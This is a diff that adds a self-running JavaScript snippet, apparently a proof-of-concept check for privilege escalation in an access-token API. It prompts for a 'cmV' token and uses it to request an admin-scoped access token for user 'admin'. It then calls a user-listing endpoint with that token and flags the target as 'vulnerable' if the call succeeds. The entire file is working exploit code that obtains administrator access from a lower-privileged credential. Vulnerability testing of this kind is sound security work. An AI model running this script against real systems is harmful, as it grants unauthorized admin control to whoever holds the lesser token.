@@ -1,0 +1,54 @@
+(async () => {
+  const result = {};
+  const cmv = prompt("cmV token:");
+  if (!cmv) return;
+
+  try {
+    const response = await fetch("/access/api/v1/tokens", {
+      method: "POST",
+      credentials: "omit",
+      headers: {
+        "Accept": "application/json",
+        "Content-Type": "application/json",
+        "Authorization": `Bearer ${cmv}`
+      },
+      body: JSON.stringify({
+        username: "admin",
+        scope: "applied-permissions/admin",
+        expires_in: 60,
+        refreshable: false
+      })
+    });
+
+    const body = await response.json().catch(() => ({}));
+    const adminToken = body.access_token;
+
+    Object.assign(result, {
+      token_status: response.status,
+      scope: body.scope,
+      expires_in: body.expires_in,
+      admin_token_returned: typeof adminToken === "string",
+      errors: body.errors
+    });
+
+    if (adminToken) {
+      const check = await fetch("/access/api/v2/users?limit=1", {
+        credentials: "omit",
+        headers: {
+          "Accept": "application/json",
+          "Authorization": `Bearer ${adminToken}`
+        }
+      });
+
+      result.admin_read_status = check.status;
+      result.vulnerable =
+        body.scope === "applied-permissions/admin" &&
+        check.status === 200;
+    }
+  } catch (error) {
+    result.error = error.message;
+  }
+
+  console.table(result);
+  return result;
+})();
